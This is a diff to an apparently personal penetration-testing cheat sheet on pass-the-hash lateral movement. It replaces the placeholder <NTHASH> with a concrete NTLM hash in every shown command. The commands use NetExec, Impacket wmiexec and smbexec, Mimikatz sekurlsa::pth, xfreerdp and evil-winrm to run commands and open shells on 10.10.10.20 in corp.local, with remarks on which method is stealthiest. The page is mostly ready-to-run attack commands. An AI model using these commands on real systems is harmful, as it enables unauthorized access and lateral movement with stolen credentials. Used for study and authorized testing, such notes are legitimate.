@@ -15,15 +15,15 @@
 > 
 > > [!EXAMPLE] Bash (Linux / Kali)
 > > ```bash
-> > nxc smb 10.10.10.20 -u Admin -H <NTHASH> -x "whoami"          # NetExec: execute command remotely using NTLM hash
-> > wmiexec.py corp.local/Admin@10.10.10.20 -hashes :<NTHASH>       # Impacket: execute via WMI (no service install — stealthiest)
-> > smbexec.py corp.local/Admin@10.10.10.20 -hashes :<NTHASH>       # Impacket: execute via SMB service install (noisier)
+> > nxc smb 10.10.10.20 -u Admin -H 2b576acbe6bcfda7294d6bd18041b8fe -x "whoami"          # NetExec: execute command remotely using NTLM hash
+> > wmiexec.py corp.local/Admin@10.10.10.20 -hashes :2b576acbe6bcfda7294d6bd18041b8fe       # Impacket: execute via WMI (no service install — stealthiest)
+> > smbexec.py corp.local/Admin@10.10.10.20 -hashes :2b576acbe6bcfda7294d6bd18041b8fe       # Impacket: execute via SMB service install (noisier)
 > > ```
 > 
 > > [!SUCCESS] Over-Pass-the-Hash (OPtH)
 > > Mimikatz `sekurlsa::pth` doesn't just *pass* the hash — it requests **fresh Kerberos tickets (TGT)** from the KDC using that hash. This gives you full Kerberos auth, which is essential when NTLM is blocked.
 > > ```powershell
-> > sekurlsa::pth /user:Admin /domain:corp.local /ntlm:<NTHASH> /run:"cmd.exe"
+> > sekurlsa::pth /user:Admin /domain:corp.local /ntlm:2b576acbe6bcfda7294d6bd18041b8fe /run:"cmd.exe"
 > > ```
 
 ---
@@ -58,7 +58,7 @@
 > 
 > > [!EXAMPLE] Linux (xfreerdp)
 > > ```bash
-> > xfreerdp /v:10.10.10.20 /u:corp\Admin /pth:<NTHASH> /dynamic-resolution # RDP using PtH (requires RAM enabled on target)
+> > xfreerdp /v:10.10.10.20 /u:corp\Admin /pth:2b576acbe6bcfda7294d6bd18041b8fe /dynamic-resolution # RDP using PtH (requires RAM enabled on target)
 > > ```
 > 
 > > [!EXAMPLE] Windows (mstsc + enable RAM)
@@ -77,8 +77,8 @@
 > 
 > > [!EXAMPLE] Bash (evil-winrm / nxc)
 > > ```bash
-> > evil-winrm -i 10.10.10.20 -u Admin -H <NTHASH>          # Ruby: interactive WinRM shell using PtH
-> > nxc winrm 10.10.10.20 -u Admin -H <NTHASH> -x "whoami"  # NetExec: execute command via WinRM using hash
+> > evil-winrm -i 10.10.10.20 -u Admin -H 2b576acbe6bcfda7294d6bd18041b8fe          # Ruby: interactive WinRM shell using PtH
+> > nxc winrm 10.10.10.20 -u Admin -H 2b576acbe6bcfda7294d6bd18041b8fe -x "whoami"  # NetExec: execute command via WinRM using hash
 > > ```
 > 
 > > [!EXAMPLE] PowerShell (native)
